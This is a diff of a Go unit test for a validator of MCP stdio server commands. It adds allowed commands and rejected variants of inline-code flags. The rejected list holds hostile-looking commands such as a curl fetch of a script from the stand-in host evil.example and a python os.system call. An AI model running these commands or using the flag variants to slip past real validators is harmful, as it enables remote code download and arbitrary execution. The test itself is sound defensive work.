@@ -67,7 +67,9 @@ func TestValidateMCPServer(t *testing.T) {
 			"uvx mcp-weather",
 			"npx -y @modelcontextprotocol/server-filesystem /tmp",
 			"/usr/bin/python3 /app/mcp_server.py",
+			"python3 -m mcp_calc --config /etc/cfg.yaml",
 			"node /app/server.js",
+			"node --preserve-symlinks /app/server.js",
 		}
 		for _, cmd := range valid {
 			assert.NoError(t, ValidateStdioCommand(cmd), "cmd=%q 应放行", cmd)
@@ -79,8 +81,13 @@ func TestValidateMCPServer(t *testing.T) {
 			"zsh -c ls",
 			"curl http://evil.example/a.sh",
 			"python3 -c 'import os; os.system(\"id\")'",
+			"python3 -c\"import os\"",
+			"python3 -uc 'import os'",
 			"node -e 'process.exit(1)'",
+			"node -e\"1+1\"",
 			"node --eval '1+1'",
+			"node --eval=1+1",
+			"node --print=1+1",
 		}
 		for _, cmd := range invalid {
 			assert.Error(t, ValidateStdioCommand(cmd), "cmd=%q 必须被拒绝", cmd)
